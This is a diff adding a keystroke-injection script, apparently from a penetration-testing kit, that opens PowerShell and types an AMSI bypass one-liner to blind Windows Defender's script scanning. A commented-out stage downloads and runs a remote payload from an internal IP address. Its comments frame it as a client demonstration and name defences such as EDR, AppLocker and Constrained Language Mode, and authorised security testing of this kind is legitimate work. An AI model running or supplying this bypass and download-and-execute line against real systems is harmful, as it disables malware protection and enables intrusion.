@@ -1,0 +1,60 @@
+REM ============================================================
+REM  07 AMSI BYPASS  -  expert
+REM ============================================================
+REM   What it proves: signature-based protection is a speed bump.
+REM
+REM   ATTACKER VIEW, honestly:
+REM
+REM   Defender does not catch "PowerShell" - it catches specific
+REM   strings. AMSI is the interface PowerShell uses to ask Defender
+REM   "is this string malicious?". Patch AMSI out of the process and
+REM   the answer is always "no".
+REM
+REM   The classic technique is to corrupt the amsi.dll function in
+REM   memory before the payload runs. It is public, it is documented,
+REM   and it still works on a fully patched Windows 11 in many
+REM   configurations - which is the entire point of running this test.
+REM
+REM   WHAT DEFEATS IT: not signatures. Behaviour. A process that
+REM   patches its own memory and then opens a socket looks abnormal
+REM   regardless of what the strings say. This is the argument for
+REM   EDR over antivirus, and it is the argument this script exists
+REM   to make in a client report.
+REM
+REM   NOTE: this only patches the CURRENT process. Every new
+REM   powershell.exe starts with AMSI intact again.
+REM ============================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING powershell
+DELAY 600
+ENTER
+DELAY 2500
+
+REM --- stage 1: the bypass itself ---------------------------
+REM AmsiUtils field 'amsiInitFailed' -> true makes every later
+REM scan return "clean" instead of "malicious".
+STRINGLN $a=[Ref].Assembly.GetTypes();Foreach($b in $a) {if ($b.Name -like "*iUtils") {$c=$b}};$d=$c.GetFields('NonPublic,Static');Foreach($e in $d) {if ($e.Name -like "*Context") {$f=$e}};$g=$f.GetValue($null);[IntPtr]$p=$g;[Int32[]]$z=@(0);$f.SetValue($null,$z)
+DELAY 1500
+
+REM --- stage 2: prove AMSI is now blind --------------------
+REM 'amsiutils' is a string Defender flags in a normal session.
+STRINGLN "AMSI is now: " + [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').GetValue($null)
+DELAY 1200
+
+REM --- stage 3: the payload that would normally be blocked --
+REM Uncomment to show the client the difference.
+REM STRINGLN IEX (New-Object Net.WebClient).DownloadString('http://192.168.1.50/payload.ps1')
+REM DELAY 4000
+
+REM ------------------------------------------------------------
+REM   WHAT TO PUT IN THE REPORT
+REM   1. AMSI was patchable from an unelevated PowerShell session
+REM   2. no prompt, no dialog, no user interaction
+REM   3. detection only happened (or not) at the network layer
+REM   The fix is not "block powershell.exe" - every admin needs it.
+REM   The fix is AppLocker + Constrained Language Mode, which stops
+REM   the type resolution this script depends on.
+REM ------------------------------------------------------------
